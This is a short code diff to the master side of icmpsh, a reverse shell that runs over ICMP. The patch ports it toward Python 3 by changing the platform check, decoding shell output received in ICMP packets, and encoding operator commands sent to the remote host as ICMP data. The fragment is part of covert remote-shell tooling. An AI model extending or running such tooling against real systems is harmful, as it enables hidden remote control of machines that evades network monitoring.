@@ -36,7 +36,7 @@ def setNonBlocking(fd):
     fcntl.fcntl(fd, fcntl.F_SETFL, flags)
 
 def main(src, dst):
-    if sys.platform == "nt":
+    if os.name == "nt":
         sys.stderr.write('icmpsh master can only run on Posix systems\n')
         sys.exit(255)
 
@@ -100,7 +100,8 @@ def main(src, dst):
                     data = icmppacket.get_data_as_string()
 
                     if len(data) > 0:
-                        sys.stdout.write(data)
+                        sys.stdout.write(data if isinstance(data, str) else data.decode("utf8", "replace"))
+                        sys.stdout.flush()
 
                     # Parse command from standard input
                     try:
@@ -116,7 +117,7 @@ def main(src, dst):
                     icmp.set_icmp_seq(seq_id)
 
                     # Include the command as data inside the ICMP packet
-                    icmp.contains(ImpactPacket.Data(cmd))
+                    icmp.contains(ImpactPacket.Data(cmd if isinstance(cmd, bytes) else cmd.encode("utf8")))
 
                     # Calculate its checksum
                     icmp.set_icmp_cksum(0)
